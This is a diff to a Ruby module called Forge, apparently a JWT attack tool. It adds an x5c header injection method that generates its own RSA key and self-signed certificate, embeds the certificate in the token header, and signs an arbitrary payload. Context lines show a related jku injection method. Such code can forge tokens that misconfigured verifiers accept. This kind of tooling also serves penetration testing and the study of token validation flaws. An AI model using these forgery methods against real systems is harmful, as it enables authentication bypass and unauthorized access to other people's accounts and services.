@@ -66,6 +66,31 @@ module Forge
       { "token" => rsa_token(key, header, payload), "private_key" => key.to_pem }
     end
 
+    def x5c_injection(token, payload)
+      key = OpenSSL::PKey::RSA.new(2048)
+      certificate = self_signed(key)
+      header = token.header.merge("alg" => "RS256", "x5c" => [standard64(certificate.to_der)])
+      { "token" => rsa_token(key, header, payload), "private_key" => key.to_pem }
+    end
+
+    def self_signed(key)
+      certificate = OpenSSL::X509::Certificate.new
+      certificate.version = 2
+      certificate.serial = OpenSSL::BN.new(OpenSSL::Random.random_bytes(8).unpack1("Q>"))
+      name = OpenSSL::X509::Name.parse("/CN=forge")
+      certificate.subject = name
+      certificate.issuer = name
+      certificate.public_key = key.public_key
+      certificate.not_before = Time.now - 3600
+      certificate.not_after = Time.now + 3600
+      certificate.sign(key, OpenSSL::Digest.new("SHA256"))
+      certificate
+    end
+
+    def standard64(bytes)
+      [bytes].pack("m0")
+    end
+
     def jku_injection(token, url, payload)
       key = OpenSSL::PKey::RSA.new(2048)
       kid = token.header["kid"] || "forge"
